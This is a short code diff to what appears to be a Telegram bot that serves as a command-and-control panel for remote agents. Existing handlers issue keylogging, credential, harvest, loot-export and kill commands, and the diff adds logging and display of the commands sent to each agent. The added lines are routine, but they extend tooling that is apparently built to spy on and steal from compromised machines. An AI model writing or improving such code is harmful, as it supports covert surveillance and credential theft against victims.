@@ -159,6 +159,7 @@ class Bot:
         else:
             raw = args
         task_id = await store.enqueue(agent_id, cmd, raw)
+        await store.add_event(agent_id, cmd)
         for _ in range(15):
             await asyncio.sleep(2)
             task = await store.get_task(task_id)
@@ -562,6 +563,15 @@ class Bot:
     async def cb_keys(self, cq: CallbackQuery) -> None:
         await cq.answer()
         await self.run_task(cq.message, self._cid(cq), "keys", label="⌨️ лог клавиш")
+
+    async def cb_events(self, cq: CallbackQuery) -> None:
+        await cq.answer()
+        rows = await store.events(self._cid(cq))
+        if not rows:
+            await self.say(cq, "Событий нет")
+            return
+        text = "\n".join(f"{time.strftime('%d.%m %H:%M', time.localtime(r['created_at']))} {html.escape(r['cmd'])}" for r in rows)
+        await self.say(cq, "<b>События</b>\n" + text)
 
     async def cb_loot_pc(self, cq: CallbackQuery) -> None:
         await cq.answer()
@@ -1013,6 +1023,7 @@ def build_router(bot: Bot) -> Router:
     r.callback_query(F.data.startswith("creds:"))(bot.cb_creds)
     r.callback_query(F.data.startswith("harvest:"))(bot.cb_harvest)
     r.callback_query(F.data.startswith("loot:"))(bot.cb_loot_pc)
+    r.callback_query(F.data.startswith("events:"))(bot.cb_events)
     r.callback_query(F.data == "loot_export")(bot.cb_loot_export)
     r.callback_query(F.data.startswith("note:"))(bot.cb_note)
     r.callback_query(F.data.startswith("kill:"))(bot.cb_kill)
